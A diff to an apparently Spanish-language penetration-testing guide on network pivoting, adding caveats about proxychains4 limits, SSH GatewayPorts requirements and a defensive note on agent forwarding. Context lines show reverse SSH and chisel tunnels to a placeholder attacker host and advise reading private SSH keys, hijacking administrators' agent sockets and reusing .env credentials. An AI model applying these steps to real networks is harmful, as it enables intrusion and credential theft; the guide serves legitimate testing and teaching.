@@ -83,6 +83,8 @@ $ proxychains4 -q curl -sI "http://10.10.20.15:8080/health"
 
 **Tip de OpSec:** la bandera `-q` (*quiet*) en `proxychains4` evita llenar tu terminal con líneas de depuración de cada conexión.
 
+**Limitaciones:** `proxychains4` solo redirige aplicaciones compatibles con proxies y no convierte automáticamente cualquier programa en un cliente SOCKS. Algunas aplicaciones resuelven DNS directamente o usan protocolos que no funcionan bien con este enfoque.
+
 ### 3. Remote Port Forwarding (`-R`): exponer un servicio interno hacia ti
 
 Útil cuando **no puedes conectarte por SSH desde fuera**, pero el host pivote sí puede iniciar una conexión SSH saliente hacia tu servidor:
@@ -91,6 +93,8 @@ $ proxychains4 -q curl -sI "http://10.10.20.15:8080/health"
 # Comando (en el host pivote): reenviar el puerto interno 8085 al puerto 8085 de tu máquina
 $ ssh -N -R 127.0.0.1:8085:127.0.0.1:8085 operador@tu-ip-atacante
 ```
+
+Este comando solo funciona si el servidor SSH remoto permite `GatewayPorts`/`AllowTcpForwarding`, el firewall permite la conexión saliente y el puerto remoto está disponible. `127.0.0.1` limita el reenvío al propio servidor remoto; para exponerlo a otras interfaces se necesitan permisos adicionales y una configuración explícita.
 
 ## Fase 3: Pivoting avanzado sin SSH (`ligolo-ng` y `chisel`)
 
@@ -114,7 +118,7 @@ $ ./chisel client tu-ip-atacante:8443 R:socks
 
 Una vez que tienes visibilidad hacia `10.10.20.0/24`, evita lanzar escaneos ruidosos o ataques de diccionario. Prioriza **reutilizar material legítimo encontrado en el pivote**:
 
-* **Llaves SSH internas, `~/.ssh/config` y `SSH Agent Forwarding`:** revisa `~/.ssh/id_rsa`, `~/.ssh/id_ed25519`, el archivo `~/.ssh/config` (donde suelen definirse alias de *hosts* internos, usuarios y rutas de llaves) y si existe algún socket `SSH_AUTH_SOCK` activo en `/tmp/ssh-*/agent.*` de sesiones legítimas de administradores.
+* **Llaves SSH internas, `~/.ssh/config` y `SSH Agent Forwarding`:** revisa `~/.ssh/id_rsa`, `~/.ssh/id_ed25519`, el archivo `~/.ssh/config` (donde suelen definirse alias de *hosts* internos, usuarios y rutas de llaves) y cualquier socket `SSH_AUTH_SOCK` activo en `/tmp/ssh-*/agent.*` de sesiones legítimas de administradores. Un agente disponible puede permitir reutilizar una identidad legítima; por eso, desde el lado defensivo debe limitarse el forwarding y protegerse el socket.
 
 * **Reutilización de credenciales:** contraseñas de bases de datos, variables de entorno (`.env`) o archivos de configuración que suelen repetirse en cuentas locales o paneles internos.
 
